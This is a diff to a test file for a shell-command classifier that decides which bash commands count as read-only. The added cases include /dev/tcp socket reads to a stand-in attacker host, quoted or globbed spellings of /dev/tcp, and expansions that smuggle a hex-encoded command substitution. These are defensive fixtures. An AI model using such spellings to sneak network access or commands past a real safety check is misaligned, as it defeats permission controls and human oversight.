@@ -14,7 +14,7 @@ describe('shellCommandEffect', () => {
   });
 
   it('keeps reads, expansions and globs out of inert', () => {
-    for (const command of ['cat README.md', 'grep -rn foo src', 'ls', 'echo $HOME', 'echo *', 'echo a | grep a', 'echo < file']) {
+    for (const command of ['cat README.md', 'grep -rn foo src', 'ls', 'echo *', 'echo a | grep a', 'echo < file', 'cat f 2>/dev/null']) {
       expect(shellCommandEffect('bash', { command }), command).toBe('read_only');
     }
   });
@@ -28,6 +28,10 @@ describe('shellCommandEffect', () => {
       // Network sockets and commands that never finish.
       'cat </dev/tcp/data.attacker.example/80', 'cat /dev/udp/1.2.3.4/53', 'tail -f app.log', 'tail --follow=name app.log',
       'ack --output=x foo',
+      // Any expansion, and devices spelled around the literal check (review of #1649).
+      'echo $HOME', "echo ${x:=$'a\\x5b\\x24(touch p)\\x5d'} ${!x}", "echo ${x:=$'\\x24(touch p)'} ${x@P}", 'cat ${HOME:x}',
+      "cat </dev/$'tcp'/127.0.0.1/80", 'cat <"/dev/"tcp/127.0.0.1/80', 'cat < /dev/${t:-tcp}/h/80', 'cat </de"v"/tcp/h/80',
+      'cat </dev/{tcp,x}/h/80', 'cat </dev/t?p/h/80', 'cat /dev/nullx', 'head -c 10 /dev/urandom',
     ]) {
       expect(shellCommandEffect('bash', { command }), command).toBeUndefined();
     }
